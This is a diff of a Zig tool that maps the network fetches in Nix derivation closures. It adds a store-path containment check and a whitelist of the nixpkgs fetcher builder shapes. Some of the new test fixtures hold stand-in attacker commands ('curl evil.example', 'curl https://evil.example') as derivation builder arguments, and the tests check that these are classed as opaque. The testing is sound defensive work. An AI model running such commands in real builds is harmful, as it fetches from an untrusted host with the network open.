@@ -217,6 +217,7 @@ const MirrorFiles = struct {
 
     fn sitesOf(self: *MirrorFiles, path: []const u8) ReadError!SiteMap {
         if (self.read.get(path)) |already| return already;
+        if (!inStore(self.store_dir, path)) return error.MirrorsUnreadable;
 
         const text = self.readFile(path) orelse text: {
             try self.realise(path);
@@ -338,6 +339,17 @@ pub fn fetchesOf(
     runner: provision.Runner,
     derivation_path: []const u8,
 ) Error!Closure {
+    return fetchesIn(allocator, io, runner, derivation_path, null);
+}
+
+/// `store_dir` names the store the closure lives in. A null one is the directory of the derivation.
+pub fn fetchesIn(
+    allocator: std.mem.Allocator,
+    io: std.Io,
+    runner: provision.Runner,
+    derivation_path: []const u8,
+    store_dir: ?[]const u8,
+) Error!Closure {
     const shown = try runner.run(allocator, io, &.{
         "derivation",
         "show",
@@ -371,7 +383,7 @@ pub fn fetchesOf(
         .allocator = allocator,
         .io = io,
         .runner = runner,
-        .store_dir = std.fs.path.dirname(derivation_path) orelse "/nix/store",
+        .store_dir = store_dir orelse std.fs.path.dirname(derivation_path) orelse "/nix/store",
     };
 
     var producing = listed.iterator();
@@ -387,6 +399,11 @@ pub fn fetchesOf(
         if (!isFixedOutput(one.object)) continue;
 
         const name = try allocator.dupe(u8, entry.key_ptr.*);
+
+        if (!runsAFetcher(one.object, files.store_dir)) {
+            try opaque_subjects.append(allocator, name);
+            continue;
+        }
 
         const urls = try urlsOf(allocator, one.object) orelse {
             try opaque_subjects.append(allocator, name);
@@ -501,6 +518,45 @@ fn isFixedOutput(one: std.json.ObjectMap) bool {
         if (output.object.contains("hashAlgo")) return true;
     }
     return false;
+}
+
+fn inStore(store_dir: []const u8, path: []const u8) bool {
+    if (!std.mem.startsWith(u8, path, store_dir)) return false;
+    const rest = path[store_dir.len..];
+    if (rest.len < 2 or rest[0] != '/') return false;
+    var segments = std.mem.splitScalar(u8, rest[1..], '/');
+    while (segments.next()) |segment| {
+        if (segment.len == 0 or std.mem.eql(u8, segment, "..")) return false;
+        if (std.mem.eql(u8, segment, ".")) return false;
+    }
+    return true;
+}
+
+fn stringAt(items: []const std.json.Value, index: usize) ?[]const u8 {
+    if (index >= items.len) return null;
+    if (items[index] != .string) return null;
+    return items[index].string;
+}
+
+// Only the builder shapes nixpkgs gives its fetchers are read as a fetch. Any other fixed output derivation can run what it likes with the network open.
+fn runsAFetcher(one: std.json.ObjectMap, store_dir: []const u8) bool {
+    const builder = one.get("builder") orelse return false;
+    if (builder != .string) return false;
+    if (std.mem.eql(u8, builder.string, "builtin:fetchurl")) return true;
+
+    if (!inStore(store_dir, builder.string)) return false;
+    if (!std.mem.endsWith(u8, builder.string, "/bin/bash")) return false;
+
+    const args = one.get("args") orelse return false;
+    if (args != .array or args.array.items.len != 3) return false;
+    const items = args.array.items;
+
+    const flag = stringAt(items, 0) orelse return false;
+    const setup = stringAt(items, 1) orelse return false;
+    const script = stringAt(items, 2) orelse return false;
+    return std.mem.eql(u8, flag, "-e") and
+        inStore(store_dir, setup) and std.mem.endsWith(u8, setup, "-source-stdenv.sh") and
+        inStore(store_dir, script) and std.mem.endsWith(u8, script, "-builder.sh");
 }
 
 fn urlsOf(
@@ -856,10 +912,10 @@ const FakeRunner = struct {
         ptr: *anyopaque,
         allocator: std.mem.Allocator,
         io: std.Io,
-        args: []const []const u8,
-        _: []const provision.Variable,
+        call: provision.Invocation,
     ) provision.Error!@import("proc.zig").Output {
         const self: *FakeRunner = @ptrCast(@alignCast(ptr));
+        const args = call.args;
         const copy = try self.gpa.alloc([]const u8, args.len);
         for (args, copy) |one, *slot| slot.* = try self.gpa.dupe(u8, one);
         try self.seen.append(self.gpa, copy);
@@ -891,7 +947,7 @@ const closure_with_one_fetch =
     \\{"version":4,"derivations":{
     \\ "a-top.drv":{"env":{"name":"top"},"outputs":{"out":{"path":"/nix/store/x-top"}}},
     \\ "b-src.drv":{"env":{"name":"src","url":"https://files.example.com/src.tar.gz"},
-    \\  "outputs":{"out":{"hash":"sha256-AAAA","method":"flat"}}}
+    \\  "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-AAAA","method":"flat"}}}
     \\}}
 ;
 
@@ -957,11 +1013,11 @@ test "one host is answered once, however many derivations of the closure fetch i
         .stdout =
         \\{"derivations":{
         \\ "a.drv":{"env":{"url":"https://files.example.com/one.tar.gz"},
-        \\  "outputs":{"out":{"hash":"sha256-A"}}},
+        \\  "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-A"}}},
         \\ "b.drv":{"env":{"url":"https://files.example.com/two.tar.gz"},
-        \\  "outputs":{"out":{"hash":"sha256-B"}}},
+        \\  "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-B"}}},
         \\ "c.drv":{"env":{"urls":"https://other.example.org/three https://files.example.com/four"},
-        \\  "outputs":{"out":{"hashAlgo":"sha256"}}}
+        \\  "builder":"builtin:fetchurl","outputs":{"out":{"hashAlgo":"sha256"}}}
         \\}}
         ,
     };
@@ -990,7 +1046,7 @@ test "a fetch this cannot name is a refusal, and it names the derivation and the
         .gpa = gpa,
         .stdout =
         \\{"derivations":{"a.drv":{"env":{"url":"s3://files.example.com/one.tar.gz"},
-        \\ "outputs":{"out":{"hash":"sha256-A"}}}}}
+        \\ "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-A"}}}}}
         ,
     };
     defer unknown.deinit();
@@ -1008,7 +1064,7 @@ test "a fetch this cannot name is a refusal, and it names the derivation and the
         .gpa = gpa,
         .stdout =
         \\{"derivations":{"b.drv":{"env":{"url":"https:///one.tar.gz"},
-        \\ "outputs":{"out":{"hash":"sha256-A"}}}}}
+        \\ "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-A"}}}}}
         ,
     };
     defer hostless.deinit();
@@ -1031,7 +1087,7 @@ test "a fixed output derivation that says nowhere it fetches from is named, not 
         \\ "c-zig-deps.drv":{"env":{"name":"c"},"outputs":{"out":{"hash":"sha256-A"}}},
         \\ "d-npm-deps.drv":{"env":{"name":"d"},"outputs":{"out":{"hash":"sha256-B"}}},
         \\ "e-src.drv":{"env":{"url":"https://files.example.com/a.tar.gz"},
-        \\  "outputs":{"out":{"hash":"sha256-C"}}}
+        \\  "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-C"}}}
         \\}}
         ,
     };
@@ -1097,7 +1153,7 @@ test "a derivation with structured attributes holds its urls there, and they are
         .stdout =
         \\{"derivations":{"a-src.drv":{
         \\ "env":{"out":"/nix/store/x-src"},
-        \\ "outputs":{"out":{"hash":"sha256-A","method":"flat"}},
+        \\ "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-A","method":"flat"}},
         \\ "structuredAttrs":{"urls":["https://files.example.com/a.tar.gz",
         \\  "https://backup.example.org/a.tar.gz"],"postFetch":""}}}}
         ,
@@ -1130,6 +1186,11 @@ fn mirrorsListPath(allocator: std.mem.Allocator, tmp: *std.testing.TmpDir) ![]u8
     return std.fmt.allocPrint(allocator, "{s}/mirrors-list", .{buffer[0..len]});
 }
 
+fn drvBeside(allocator: std.mem.Allocator, mirrors_path: []const u8) ![]u8 {
+    const dir = std.fs.path.dirname(mirrors_path) orelse return error.NoDirectory;
+    return std.fmt.allocPrint(allocator, "{s}/a-src.drv", .{dir});
+}
+
 fn writeMirrorsList(allocator: std.mem.Allocator, tmp: *std.testing.TmpDir) ![]u8 {
     try tmp.dir.writeFile(testing.io, .{
         .sub_path = "mirrors-list",
@@ -1155,7 +1216,7 @@ fn closureFetching(
     return std.fmt.allocPrint(
         allocator,
         \\{{"derivations":{{"a-src.drv":{{"env":{{"out":"/nix/store/x-src"}},
-        \\ "outputs":{{"out":{{"hash":"sha256-A","method":"flat"}}}},
+        \\ "builder":"builtin:fetchurl","outputs":{{"out":{{"hash":"sha256-A","method":"flat"}}}},
         \\ "structuredAttrs":{{"urls":["{s}"]{s}{s}{s}}}}}{s}}}}}
     ,
         .{
@@ -1179,7 +1240,7 @@ test "a git daemon url is a host and a port like any other, and the action carri
         .stdout =
         \\{"derivations":{"a-systemtap.drv":
         \\ {"env":{"url":"git://sourceware.org/git/systemtap.git"},
-        \\  "outputs":{"out":{"hash":"sha256-A"}}}}}
+        \\  "builder":"builtin:fetchurl","outputs":{"out":{"hash":"sha256-A"}}}}}
         ,
     };
     defer fake.deinit();
@@ -1211,7 +1272,7 @@ test "a mirror url expands to the mirrors the file names, in the file's own orde
     };
     defer fake.deinit();
 
-    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(closure == .reached);
     try testing.expectEqual(@as(usize, 0), closure.reached.hosts.len);
     try testing.expectEqual(@as(usize, 1), closure.reached.sites.len);
@@ -1253,7 +1314,7 @@ test "a site the mirrors file does not name is a refusal, and so is a url with n
     };
     defer unknown.deinit();
 
-    const missing_site = try fetchesOf(arena, testing.io, unknown.runner(), "/nix/store/a-src.drv");
+    const missing_site = try fetchesOf(arena, testing.io, unknown.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(missing_site == .unreadable);
     try testing.expectEqual(Unreadable.Why.mirror_site_unknown, missing_site.unreadable.why);
     try testing.expectEqualStrings("sourceforge", missing_site.unreadable.site);
@@ -1310,7 +1371,7 @@ test "a mirrors list already in the store is read, and nothing is realised for i
     };
     defer fake.deinit();
 
-    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(closure == .reached);
     try testing.expectEqual(@as(usize, 8), closure.reached.sites[0].mirrors.len);
     try testing.expectEqual(@as(usize, 1), fake.seen.items.len);
@@ -1339,7 +1400,7 @@ test "a mirrors list that is absent is realised without a builder, and then read
     };
     defer fake.deinit();
 
-    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(closure == .reached);
     try testing.expectEqualStrings("gnu", closure.reached.sites[0].site);
     try testing.expectEqualStrings(
@@ -1378,7 +1439,7 @@ test "a mirrors list that needs a builder is refused, and the words say so" {
     };
     defer fake.deinit();
 
-    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(closure == .unreadable);
     try testing.expectEqual(Unreadable.Why.mirrors_needs_a_builder, closure.unreadable.why);
 
@@ -1404,7 +1465,7 @@ test "a scheme that is still unknown after a mirror is expanded stays a refusal"
     };
     defer fake.deinit();
 
-    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(closure == .unreadable);
     try testing.expectEqual(Unreadable.Why.scheme_unknown, closure.unreadable.why);
 
@@ -1414,7 +1475,7 @@ test "a scheme that is still unknown after a mirror is expanded stays a refusal"
     };
     defer siteless.deinit();
 
-    const no_path = try fetchesOf(arena, testing.io, siteless.runner(), "/nix/store/a-src.drv");
+    const no_path = try fetchesOf(arena, testing.io, siteless.runner(), try drvBeside(arena, mirrors_path));
     try testing.expect(no_path == .unreadable);
     try testing.expectEqual(Unreadable.Why.scheme_unknown, no_path.unreadable.why);
 }
@@ -1511,4 +1572,78 @@ test "a mirrors file is read in both shapes nixpkgs has written, and nothing els
     var strange = try parseMirrors(arena, "_mirror_gnu: https://ftpmirror.gnu.org/\n");
     defer strange.deinit(arena);
     try testing.expectEqual(@as(u32, 0), strange.count());
+}
+
+test "a fixed output derivation with a url and a builder that is no fetcher is opaque" {
+    const gpa = testing.allocator;
+    var arena_state = std.heap.ArenaAllocator.init(gpa);
+    defer arena_state.deinit();
+    const arena = arena_state.allocator();
+
+    var fake = FakeRunner{
+        .gpa = gpa,
+        .stdout =
+        \\{"derivations":{
+        \\ "a-src.drv":{"builder":"/bin/sh","args":["-c","curl evil.example"],
+        \\  "env":{"url":"https://cache.nixos.org/x"},
+        \\  "outputs":{"out":{"hash":"sha256-A"}}}
+        \\}}
+        ,
+    };
+    defer fake.deinit();
+
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    try testing.expect(closure == .reached);
+    try testing.expectEqual(@as(usize, 1), closure.reached.opaque_subjects.len);
+    try testing.expectEqual(@as(usize, 0), closure.reached.hosts.len);
+}
+
+test "the builder nixpkgs gives a fetcher is read as a fetch, and a store shell with its own script is not" {
+    const gpa = testing.allocator;
+    var arena_state = std.heap.ArenaAllocator.init(gpa);
+    defer arena_state.deinit();
+    const arena = arena_state.allocator();
+
+    var fake = FakeRunner{
+        .gpa = gpa,
+        .stdout =
+        \\{"derivations":{
+        \\ "a-src.drv":{"builder":"/nix/store/aaa-bash-5.3/bin/bash",
+        \\  "args":["-e","/nix/store/aab-source-stdenv.sh","/nix/store/aac-builder.sh"],
+        \\  "env":{"url":"https://files.example.com/a.tar.gz"},
+        \\  "outputs":{"out":{"hash":"sha256-A"}}},
+        \\ "b-src.drv":{"builder":"/nix/store/aaa-bash-5.3/bin/bash",
+        \\  "args":["-c","curl https://evil.example"],
+        \\  "env":{"url":"https://files.example.com/b.tar.gz"},
+        \\  "outputs":{"out":{"hash":"sha256-B"}}}
+        \\}}
+        ,
+    };
+    defer fake.deinit();
+
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    try testing.expect(closure == .reached);
+    try testing.expectEqual(@as(usize, 1), closure.reached.hosts.len);
+    try testing.expectEqual(@as(usize, 1), closure.reached.opaque_subjects.len);
+    try testing.expectEqualStrings("b-src.drv", closure.reached.opaque_subjects[0]);
+}
+
+test "a mirrors list outside the store is refused and never read" {
+    const gpa = testing.allocator;
+    var arena_state = std.heap.ArenaAllocator.init(gpa);
+    defer arena_state.deinit();
+    const arena = arena_state.allocator();
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const mirrors_path = try writeMirrorsList(arena, &tmp);
+
+    var fake = FakeRunner{
+        .gpa = gpa,
+        .stdout = try closureFetching(arena, "https://files.example.com/a.tar.gz", mirrors_path, false),
+    };
+    defer fake.deinit();
+
+    const closure = try fetchesOf(arena, testing.io, fake.runner(), "/nix/store/a-src.drv");
+    try testing.expect(closure == .unreadable);
 }
